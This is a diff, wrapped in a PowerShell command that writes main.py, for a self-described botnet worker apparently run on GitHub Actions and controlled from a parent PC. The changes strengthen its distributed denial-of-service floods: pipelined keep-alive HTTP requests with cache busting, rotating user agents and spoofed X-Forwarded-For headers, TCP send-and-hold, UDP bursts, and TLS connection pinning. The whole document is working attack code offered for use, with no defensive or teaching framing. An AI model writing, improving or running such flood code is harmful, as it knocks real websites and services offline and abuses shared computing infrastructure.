@@ -1,12 +1,14 @@
+cd D:\24\ddos\github
+@'
 # main.py — TeamACE botnet ワーカー
-#   ping/tcp/udp/http + TLS(443) + path + bust + 連続ラウンド + pin保持 + STOP即停止
-#   payload: {"start":..,"duration":600,"repeat":10,"gap":0,"mode":"http","host":"example.com","ip":"","port":443,"bytes":0,"path":"/search?q=test","bust":1,"conns":1536,"timeout":1.2,"pin":32}
-#   STOP:    {"stop":true}  → 走っている接続タスクを cancel して即 ready に戻る
+#   強化版: http(keep-alive/pipeline/本文読み/UAランダム) / tcp(snd+hold) / udp(burst+rand) / pin(TLS GET保持)
+#   反映は Commit 後に Run workflow し直し。
 
 import asyncio
 import json
 import os
 import queue
+import random
 import socket
 import ssl
 import struct
@@ -31,6 +33,12 @@ WORKER_ENV = (os.environ.get("WORKER") or "").strip()
 TAG = (os.environ.get("TAG") or "A").strip() or "A"
 STATS_TOPIC = (STATS_BASE + "-" + TAG.lower() + WORKER_ENV.zfill(2)) if WORKER_ENV else STATS_BASE
 CRLF = bytes((13, 10))
+
+UA_POOL = [
+    "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/132.0.0.0 Safari/537.36",
+    "Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) AppleWebKit/605.1.15 (KHTML, like Gecko) Version/18.2 Safari/605.1.15",
+    "Mozilla/5.0 (X11; Linux x86_64; rv:134.0) Gecko/20100101 Firefox/134.0",
+]
 
 
 def _fork_name():
@@ -100,6 +108,13 @@ def default_cfg():
         "gap": 0.0,
         "path": os.environ.get("HTTP_PATH", "/"),
         "bust": 1,
+        "ka": int(os.environ.get("KA") or 1),
+        "pipe": int(os.environ.get("PIPE") or 0),
+        "rd": int(os.environ.get("RD") or 0),
+        "hold": float(os.environ.get("HOLD") or 0.0),
+        "snd": int(os.environ.get("SND") or 1),
+        "uburst": int(os.environ.get("UBURST") or 16),
+        "urand": int(os.environ.get("URAND") or 0),
     }
 
 
@@ -113,14 +128,14 @@ def merge_cfg(base, over):
         cfg["host"] = str(over["host"]).strip()
     if "ip" in over:
         cfg["ip"] = str(over.get("ip") or "").strip()
-    for k in ("port", "bytes", "conns", "pin", "repeat", "bust"):
+    for k in ("port", "bytes", "conns", "pin", "repeat", "bust", "ka", "pipe", "rd", "snd", "uburst", "urand"):
         v = over.get(k)
         if v not in (None, ""):
             try:
                 cfg[k] = int(float(v))
             except Exception:
                 pass
-    for k in ("timeout", "gap"):
+    for k in ("timeout", "gap", "hold"):
         v = over.get(k)
         if v not in (None, ""):
             try:
@@ -172,6 +187,11 @@ def publish_stats(phase, elapsed, stats, cfg=None, final=False, retries=2):
         msg["conns"] = cfg.get("conns")
         msg["timeout"] = cfg.get("timeout")
         msg["repeat"] = cfg.get("repeat")
+        msg["ka"] = cfg.get("ka")
+        msg["rd"] = cfg.get("rd")
+        msg["hold"] = cfg.get("hold")
+        msg["snd"] = cfg.get("snd")
+        msg["uburst"] = cfg.get("uburst")
     data = json.dumps(msg, separators=(",", ":"), ensure_ascii=False).encode("utf-8")
     for attempt in range(retries + 1):
         try:
@@ -200,6 +220,51 @@ def make_payload(n):
         return b""
     chunk = os.urandom(min(n, 2048))
     return (chunk * (n // len(chunk) + 1))[:n]
+
+
+def http_head(host, method, path, payload, keep):
+    ua = random.choice(UA_POOL)
+    h = ("%s %s HTTP/1.1" % (method, path)).encode()
+    h += CRLF + ("Host: %s" % host).encode() + CRLF
+    h += b"User-Agent: " + ua.encode() + CRLF
+    h += b"Accept: text/html,application/xhtml+xml,application/json;q=0.9,*/*;q=0.8" + CRLF
+    h += b"Accept-Language: ja,en-US;q=0.8,en;q=0.6" + CRLF
+    h += b"Accept-Encoding: gzip, deflate, br" + CRLF
+    h += b"Cache-Control: no-cache" + CRLF
+    h += b"Pragma: no-cache" + CRLF
+    if random.random() < 0.6:
+        fake = "%d.%d.%d.%d" % (random.randint(1, 223), random.randint(0, 255), random.randint(0, 255), random.randint(1, 254))
+        h += ("X-Forwarded-For: %s" % fake).encode() + CRLF
+        h += ("X-Real-IP: %s" % fake).encode() + CRLF
+    h += b"Connection: " + (b"keep-alive" if keep else b"close") + CRLF
+    if payload:
+        h += b"Content-Type: application/x-www-form-urlencoded" + CRLF
+        h += ("Content-Length: %d" % len(payload)).encode() + CRLF
+    h += CRLF
+    return h + (payload or b"")
+
+
+async def http_read_resp(reader, tmo, rd, stats):
+    line = await asyncio.wait_for(reader.readline(), tmo)
+    if not line:
+        stats["err"] += 1
+        bump(stats, "http:empty")
+        return False
+    parts = line.split()
+    code = parts[1].decode("ascii", "replace") if len(parts) > 1 else "?"
+    bump(stats, "http:" + code)
+    stats["ok"] += 1
+    while True:
+        hl = await asyncio.wait_for(reader.readline(), tmo)
+        if not hl or not hl.strip():
+            break
+    if rd > 0:
+        try:
+            got = await asyncio.wait_for(reader.read(rd), tmo)
+            stats["bytes"] += len(got)
+        except Exception:
+            pass
+    return True
 
 
 async def ping_once(ip, port, packet, stats, tmo):
@@ -236,7 +301,10 @@ async def ping_once(ip, port, packet, stats, tmo):
             pass
 
 
-async def tcp_once(ip, port, payload, stats, tmo):
+async def tcp_conn(ip, port, cfg, blobs, stats, tmo):
+    payload = blobs["payload"]
+    snd = max(1, int(cfg.get("snd") or 1))
+    hold = max(0.0, float(cfg.get("hold") or 0))
     stats["sent"] += 1
     try:
         reader, writer = await asyncio.wait_for(asyncio.open_connection(ip, port), tmo)
@@ -246,13 +314,28 @@ async def tcp_once(ip, port, payload, stats, tmo):
         return
     stats["connected"] += 1
     try:
-        writer.write(payload)
-        await writer.drain()
-        stats["bytes"] += len(payload)
-        try:
-            await asyncio.wait_for(reader.read(64), min(tmo, 1.0))
-        except Exception:
-            pass
+        for i in range(snd):
+            writer.write(payload)
+            await writer.drain()
+            stats["bytes"] += len(payload)
+            if i > 0:
+                stats["sent"] += 1
+        if hold > 0:
+            t_end = time.time() + hold
+            while time.time() < t_end:
+                left = max(0.05, min(1.0, t_end - time.time()))
+                try:
+                    chunk = await asyncio.wait_for(reader.read(8192), left)
+                except asyncio.TimeoutError:
+                    continue
+                if not chunk:
+                    break
+                stats["bytes"] += len(chunk)
+        else:
+            try:
+                await asyncio.wait_for(reader.read(64), min(tmo, 1.0))
+            except Exception:
+                pass
         stats["ok"] += 1
     except Exception as e:
         stats["err"] += 1
@@ -264,15 +347,18 @@ async def tcp_once(ip, port, payload, stats, tmo):
             pass
 
 
-async def http_once(ip, port, host, cfg, payload, stats, tmo):
-    stats["sent"] += 1
-    path = str(cfg.get("path") or "/")
-    if cfg.get("bust", 1):
-        sep = "&" if "?" in path else "?"
-        path = "%s%sb=%d" % (path, sep, int(time.time() * 1000) % 1000000007)
+async def http_conn(ip, cfg, blobs, stats, tmo):
+    host = cfg["host"]
+    port = int(cfg["port"])
+    ka = max(1, int(cfg.get("ka") or 1))
+    rd = max(0, int(cfg.get("rd") or 0))
+    hold = max(0.0, float(cfg.get("hold") or 0))
+    pipe = bool(int(cfg.get("pipe") or 0))
+    payload = blobs["payload"]
     method = "POST" if payload else "GET"
+    stats["sent"] += 1
     try:
-        if int(port) == 443:
+        if port == 443:
             ctx = ssl.create_default_context()
             ctx.check_hostname = False
             ctx.verify_mode = ssl.CERT_NONE
@@ -286,28 +372,44 @@ async def http_once(ip, port, host, cfg, payload, stats, tmo):
         return
     stats["connected"] += 1
     try:
-        head = ("%s %s HTTP/1.1" % (method, path)).encode()
-        head += CRLF + ("Host: %s" % host).encode() + CRLF
-        head += b"User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64)" + CRLF
-        head += b"Accept: */*" + CRLF
-        head += b"Accept-Encoding: gzip, br" + CRLF
-        head += b"Connection: close" + CRLF
-        if payload:
-            head += b"Content-Type: application/x-www-form-urlencoded" + CRLF
-            head += ("Content-Length: %d" % len(payload)).encode() + CRLF
-        head += CRLF
-        writer.write(head + (payload or b""))
-        await writer.drain()
-        stats["bytes"] += len(head) + len(payload or b"")
-        line = await asyncio.wait_for(reader.readline(), tmo)
-        if line:
-            parts = line.split()
-            code = parts[1].decode("ascii", "replace") if len(parts) > 1 else "?"
-            bump(stats, "http:" + code)
-            stats["ok"] += 1
+        base = str(cfg.get("path") or "/")
+        paths = []
+        for i in range(ka):
+            p = base
+            if cfg.get("bust", 1):
+                sep = "&" if "?" in p else "?"
+                p = "%s%sb=%d" % (p, sep, (int(time.time() * 1000) + i * 7919 + random.randint(0, 9999)) % 1000000007)
+            paths.append(p)
+        if pipe and ka > 1:
+            buf = b"".join(http_head(host, method, p, payload, i < ka - 1) for i, p in enumerate(paths))
+            writer.write(buf)
+            await writer.drain()
+            stats["bytes"] += len(buf)
+            stats["sent"] += ka - 1
+            for i in range(ka):
+                if not await http_read_resp(reader, tmo, 0, stats):
+                    break
         else:
-            stats["err"] += 1
-            bump(stats, "http:empty")
+            for i, p in enumerate(paths):
+                buf = http_head(host, method, p, payload, i < ka - 1)
+                writer.write(buf)
+                await writer.drain()
+                stats["bytes"] += len(buf)
+                if i > 0:
+                    stats["sent"] += 1
+                if not await http_read_resp(reader, tmo, rd, stats):
+                    break
+        if hold > 0:
+            t_end = time.time() + hold
+            while time.time() < t_end:
+                left = max(0.05, min(1.0, t_end - time.time()))
+                try:
+                    chunk = await asyncio.wait_for(reader.read(8192), left)
+                except asyncio.TimeoutError:
+                    continue
+                if not chunk:
+                    break
+                stats["bytes"] += len(chunk)
     except Exception as e:
         stats["err"] += 1
         bump(stats, "read:" + type(e).__name__)
@@ -337,9 +439,9 @@ async def udp_once(ip, port, payload, stats):
 async def one_shot(ip, cfg, blobs, stats, tmo):
     m = cfg["mode"]
     if m == "tcp":
-        await tcp_once(ip, cfg["port"], blobs["payload"], stats, tmo)
+        await tcp_conn(ip, cfg["port"], cfg, blobs, stats, tmo)
     elif m == "http":
-        await http_once(ip, cfg["port"], cfg["host"], cfg, blobs["payload"], stats, tmo)
+        await http_conn(ip, cfg, blobs, stats, tmo)
     elif m == "udp":
         await udp_once(ip, cfg["port"], blobs["payload"], stats)
     else:
@@ -362,27 +464,38 @@ async def worker(deadline, ip, cfg, blobs, stats, tmo):
         await one_shot(ip, cfg, blobs, stats, tmo)
 
 
-async def udp_worker(deadline, ip, port, payload, stats):
+async def udp_worker(deadline, ip, port, payload, cfg, stats):
+    burst = max(1, int(cfg.get("uburst") or 16))
+    urand = int(cfg.get("urand") or 0)
+    full = payload or b"x"
     try:
         sock = socket.socket(socket.AF_INET, socket.SOCK_DGRAM)
         sock.setblocking(False)
+        try:
+            sock.setsockopt(socket.SOL_SOCKET, socket.SO_SNDBUF, 1 << 20)
+        except Exception:
+            pass
     except Exception as e:
         stats["err"] += 1
         bump(stats, "socket:" + type(e).__name__)
         return
     try:
         while time.time() < deadline:
-            try:
-                sock.sendto(payload, (ip, port))
-                stats["sent"] += 1
-                stats["ok"] += 1
-                stats["bytes"] += len(payload)
-            except BlockingIOError:
-                pass
-            except Exception as e:
-                stats["sent"] += 1
-                stats["err"] += 1
-                bump(stats, type(e).__name__)
+            for _ in range(burst):
+                data = full
+                if urand and len(full) > 1:
+                    data = full[:random.randint(1, len(full))]
+                try:
+                    sock.sendto(data, (ip, port))
+                    stats["sent"] += 1
+                    stats["ok"] += 1
+                    stats["bytes"] += len(data)
+                except BlockingIOError:
+                    break
+                except Exception as e:
+                    stats["sent"] += 1
+                    stats["err"] += 1
+                    bump(stats, type(e).__name__)
             await asyncio.sleep(0)
     finally:
         try:
@@ -392,10 +505,19 @@ async def udp_worker(deadline, ip, port, payload, stats):
 
 
 async def pin_worker(deadline, ip, cfg, blobs, stats, tmo):
-    first = blobs["ping"] if cfg["mode"] == "ping" else blobs["payload"]
+    mode = cfg["mode"]
+    port = int(cfg["port"])
+    host = cfg["host"]
     while time.time() < deadline:
         try:
-            reader, writer = await asyncio.wait_for(asyncio.open_connection(ip, cfg["port"]), tmo)
+            if mode == "http" and port == 443:
+                ctx = ssl.create_default_context()
+                ctx.check_hostname = False
+                ctx.verify_mode = ssl.CERT_NONE
+                reader, writer = await asyncio.wait_for(
+                    asyncio.open_connection(ip, port, ssl=ctx, server_hostname=host), tmo)
+            else:
+                reader, writer = await asyncio.wait_for(asyncio.open_connection(ip, port), tmo)
         except Exception as e:
             bump(stats, "pin_c:" + type(e).__name__)
             await asyncio.sleep(0.25)
@@ -403,17 +525,27 @@ async def pin_worker(deadline, ip, cfg, blobs, stats, tmo):
         stats["connected"] += 1
         stats["sent"] += 1
         try:
-            writer.write(first)
+            if mode == "http":
+                p = str(cfg.get("path") or "/")
+                sep = "&" if "?" in p else "?"
+                p = "%s%sb=%d" % (p, sep, (int(time.time() * 1000) + random.randint(0, 99999)) % 1000000007)
+                req = http_head(host, "GET", p, b"", True)
+                writer.write(req)
+                stats["bytes"] += len(req)
+            else:
+                first = blobs["ping"] if mode == "ping" else blobs["payload"]
+                writer.write(first)
+                stats["bytes"] += len(first)
             await writer.drain()
-            stats["bytes"] += len(first)
             while time.time() < deadline:
                 try:
-                    chunk = await asyncio.wait_for(reader.read(256), 2.0)
+                    chunk = await asyncio.wait_for(reader.read(16384), 3.0)
                 except asyncio.TimeoutError:
                     continue
                 if not chunk:
                     break
                 stats["bytes"] += len(chunk)
+                await asyncio.sleep(0.05)
             stats["ok"] += 1
         except Exception as e:
             bump(stats, "pin_r:" + type(e).__name__)
@@ -440,8 +572,9 @@ async def strike(start, duration, cfg=None):
 
     delay = start - time.time()
     if delay > 0:
-        log("合図: 開始まで %.1f 秒待機 (mode=%s %s:%d conns=%d tmo=%.1fs pin=%d %ds×%d)" % (
-            delay, cfg["mode"], cfg["host"], cfg["port"], conns, tmo, pin, total, rounds))
+        log("合図: 開始まで %.1f 秒待機 (mode=%s %s:%d conns=%d tmo=%.1fs pin=%d ka=%d snd=%d ub=%d %ds×%d)" % (
+            delay, cfg["mode"], cfg["host"], cfg["port"], conns, tmo, pin,
+            int(cfg.get("ka") or 1), int(cfg.get("snd") or 1), int(cfg.get("uburst") or 16), total, rounds))
         while time.time() < start and STOP_STATE["version"] == stop_v0:
             await asyncio.sleep(min(0.25, max(0.05, start - time.time())))
         if STOP_STATE["version"] != stop_v0:
@@ -467,8 +600,11 @@ async def strike(start, duration, cfg=None):
         cfg["mode"], cfg["host"], ip, cfg["port"], cfg.get("path") or "-",
         probe["ok"], probe["err"], kinds_str(probe)))
 
-    log("=== 開始: %s %s:%s / conns=%d / tmo=%.1fs / pin=%d / %ds = %dラウンド×%.0fs gap=%.0fs ===" % (
-        cfg["mode"].upper(), cfg["host"], cfg["port"], conns, tmo, pin, total, rounds, per, gap))
+    log("=== 開始: %s %s:%s / conns=%d / tmo=%.1fs / pin=%d / ka=%d pipe=%d rd=%d snd=%d hold=%.0fs uburst=%d / %ds = %dラウンド×%.0fs ===" % (
+        cfg["mode"].upper(), cfg["host"], cfg["port"], conns, tmo, pin,
+        int(cfg.get("ka") or 1), int(cfg.get("pipe") or 0), int(cfg.get("rd") or 0),
+        int(cfg.get("snd") or 1), float(cfg.get("hold") or 0), int(cfg.get("uburst") or 16),
+        total, rounds, per))
     t0 = time.time()
     end_all = t0 + total
     await asyncio.to_thread(publish_stats, "strike", 0.0, stats, cfg)
@@ -482,7 +618,7 @@ async def strike(start, duration, cfg=None):
             break
         r_deadline = min(end_all, time.time() + per)
         if cfg["mode"] == "udp":
-            tasks = [asyncio.create_task(udp_worker(r_deadline, ip, cfg["port"], blobs["payload"], stats)) for _ in range(conns)]
+            tasks = [asyncio.create_task(udp_worker(r_deadline, ip, cfg["port"], blobs["payload"], cfg, stats)) for _ in range(conns)]
         else:
             tasks = [asyncio.create_task(worker(r_deadline, ip, cfg, blobs, stats, tmo)) for _ in range(conns)]
             if pin > 0:
@@ -630,7 +766,7 @@ async def gha_main():
                 await asyncio.to_thread(publish_stats, "ready", 0.0, LAST_STATS.get("stats") or new_stats(), cfg)
         await strike(start, duration, cfg)
     else:
-        log("最初の一斉攻撃はなし（待機のみ。go.py の y / f / a / b で発射）")
+        log("最初の一斉攻撃はなし（待機のみ。go.py の y / f / a / b / c で発射）")
 
     if time.time() < end_ts:
         log("待機中: 親PCからの合図を待ちます（残り %.0f 分）" % ((end_ts - time.time()) / 60.0))
@@ -656,3 +792,5 @@ async def main():
 
 if __name__ == "__main__":
     asyncio.run(main())
+'@ | Set-Content -Encoding utf8 main.py
+py -c "import ast;ast.parse(open('main.py',encoding='utf-8').read());print('構文OK main.py')"
